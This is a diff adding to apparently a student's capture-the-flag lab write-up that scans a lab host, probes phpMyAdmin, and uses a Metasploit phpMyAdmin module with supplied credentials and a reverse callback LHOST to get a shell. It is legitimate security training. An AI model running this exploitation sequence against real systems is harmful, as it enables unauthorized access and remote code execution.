@@ -74,3 +74,51 @@ ls
 cat root-flag.txt
 ls /home
 ```
+
+Deliverable 1.  A screenshot showing your session information from your foothold session and optionally, a screenshot showing your root shell.
+
+<img width="554" alt="Deliverable 1" src="https://user-images.githubusercontent.com/60114072/204107077-a2e2ff6d-63c2-45bc-aac8-d35a26f1dc31.png">
+
+## Another Target
+
+```
+* Terminal Window 1
+cd week11
+sudo nmap 10.0.5.28 -sV -sC
+```
+* Only port 80 is open
+* Apache httpd 2.4.52 is running on port 80
+* https://httpd.apache.org/download.cgi
+* Apache httpd 2.4.52 is the latest version of http
+```
+* Terminal Window 2
+cd week11
+curl http://10.0.5.28/phpmyadmin
+```
+
+* Went to exploitDB, found the following exploit 
+* https://www.exploit-db.com/exploits/50457
+* In kali
+```
+* Terminal Window 3
+cd week11
+sudo msfconsole
+search phpmyadmin
+info 6
+```
+
+* info 6 screenshot
+
+```
+* Terminal Window 3
+use 6
+show options
+set USERNAME gandalf
+set PASSWORD gandalfthewhite
+set RHOSTS 10.0.5.28
+set TARGETURI /phpmyadmin/index.php
+set LHOST 10.0.99.40 (do ip a in another terminal window, user wg0 address)
+save
+exploit
+```
+
